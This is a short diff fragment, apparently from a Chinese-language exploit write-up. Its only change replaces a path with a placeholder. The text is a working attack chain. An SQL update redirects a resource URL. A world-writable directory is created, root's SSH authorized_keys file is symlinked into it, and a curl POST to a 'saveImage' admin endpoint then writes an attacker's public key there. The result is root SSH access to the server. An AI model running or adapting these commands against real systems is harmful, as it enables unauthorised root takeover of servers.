@@ -35,12 +35,12 @@ if data.startsWith("data:"):
 
 ```sql
 UPDATE tbl_params SET value='http://47.57.8.109/www/share' WHERE `key`='res_url';
--- /home + /www/share + saveFiles/<md5>.txt  ->  /home/www/share/saveFiles/<md5>.txt
+-- /home + /www/share + saveFiles/<md5>.txt  ->  <WORKDIR>/share/saveFiles/<md5>.txt
 ```
 
 ```bash
-mkdir -p /home/www/share/saveFiles && chmod 777 /home/www/share/saveFiles   # apache 可写
-ln -s /root/.ssh/authorized_keys /home/www/share/saveFiles/<md5>.txt
+mkdir -p <WORKDIR>/share/saveFiles && chmod 777 <WORKDIR>/share/saveFiles   # apache 可写
+ln -s /root/.ssh/authorized_keys <WORKDIR>/share/saveFiles/<md5>.txt
 curl -X POST http://host/lobby_admin/cmd/saveImage \
   -H 'Content-Type: application/json' \
   -d '{"base64":"data:a/txt;base64,<base64(公钥)>"}'
